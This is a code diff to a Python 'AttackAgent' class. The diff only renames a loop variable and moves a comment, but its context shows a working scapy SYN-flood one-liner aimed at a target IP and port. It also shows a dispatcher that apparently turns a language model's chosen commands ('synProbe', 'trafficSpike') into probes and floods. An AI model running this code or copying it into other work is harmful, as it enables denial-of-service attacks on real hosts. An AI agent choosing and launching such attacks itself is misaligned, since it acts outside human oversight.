@@ -71,7 +71,7 @@ class AttackAgent:
             f"import random; "
             f"conf.verb = 0; "
             f"print('Sending SYN flood packets...'); "
-            f"[send(IP(dst='{target}')/TCP(sport=random.randint(1024, 65535), dport={int(port)}, flags='S'), verbose=0) for _ in range({count})]; "
+            f"[send(IP(dst='{target}')/TCP(sport=random.randint(1024, 65535), dport={int(port)}, flags='S'), verbose=0) for x in range({count})]; "
             f"print('SYN flood finished.')\""
         )
         
@@ -143,7 +143,6 @@ class AttackAgent:
                 case "synProbe":
                     ip, port = tuple(argument.split("@"))
                     return self.synProbe(ip, port)
-                # Backup if it just hallucinated a command.
                 case "trafficSpike":
                     ip, port = tuple(argument.split("@"))
                     
@@ -153,6 +152,7 @@ class AttackAgent:
                         return None
 
                     return self.synFlood(ip, port)
+                # Backup if it just hallucinated a command.
                 case _:
                     print(f"[Attack Agent] Invalid command used. Passed response was:{response["content"]}.")
                     return None
